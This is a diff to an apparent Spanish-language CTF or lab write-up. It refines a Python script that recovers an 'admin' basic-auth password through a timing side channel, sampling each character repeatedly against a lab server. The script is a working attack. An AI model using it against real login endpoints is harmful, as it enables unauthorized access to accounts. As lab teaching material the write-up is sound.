@@ -14,6 +14,12 @@ Resultado: `seclab{power attack}`
 
 Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 
+> La primera versión (un solo sample por carácter, `r.elapsed.microseconds`) es rápida pero
+> ruidosa: un error temprano arruina toda la contraseña porque cada posición depende de la
+> anterior. Esta versión toma varias muestras por carácter y se queda con el **mínimo**
+> (el ruido de red solo puede sumar atraso, nunca restarlo, así que el mínimo se acerca más
+> al tiempo real del servidor), y muestra el top5 de cada posición para ver si la señal es clara.
+
 ### Crear el script
 
 ```bash
@@ -21,33 +27,44 @@ cat > /tmp/timing.py << 'EOF'
 import requests
 import string
 
+URL = "http://10.168.192.7:7138"
+REPEATS = 15  # muestras por caracter
+
+def try_password(password: str):
+    return requests.get(URL, auth=("admin", password))
+
+def best_time(password: str):
+    best = None
+    for _ in range(REPEATS):
+        r = try_password(password)
+        if r.status_code != 401:
+            return None, r  # contraseña encontrada
+        t = r.elapsed.total_seconds()
+        if best is None or t < best:
+            best = t
+    return best, None
+
 def main():
     possible_characters = list(string.ascii_lowercase + string.ascii_uppercase + string.digits)
     password = ""
 
-    for _ in range(12):
-        max_time = -1
-        best_c = None
-
+    for pos in range(12):
+        scores = []
         for c in possible_characters:
-            possible_password = password + c
-            r = try_password(possible_password)
-
-            if r.status_code != 401:
-                print(possible_password)
+            t, r = best_time(password + c)
+            if r is not None:
+                print(password + c)
                 return
+            scores.append((t, c))
 
-            t = r.elapsed.microseconds
-            if t > max_time:
-                best_c = c
-                max_time = t
-
+        scores.sort(reverse=True)
+        best_c = scores[0][1]
         password += best_c
 
-    print(password)
+        top5 = ", ".join(f"{c!r}:{t*1000:.1f}ms" for t, c in scores[:5])
+        print(f"[{pos + 1:02d}/12] password={password}  top5=[{top5}]")
 
-def try_password(password: str):
-    return requests.get("http://10.168.192.7:7138", auth=("admin", password))
+    print(password)
 
 if __name__ == "__main__":
     main()
@@ -55,6 +72,9 @@ EOF
 ```
 
 ### Correrlo
+
+Tarda más que la versión de un solo sample (15 muestras x 62 caracteres x 12 posiciones), pero
+el "top5" que imprime en cada paso sirve para ver si hay señal real o si una posición quedó dudosa:
 
 ```bash
 python3 /tmp/timing.py
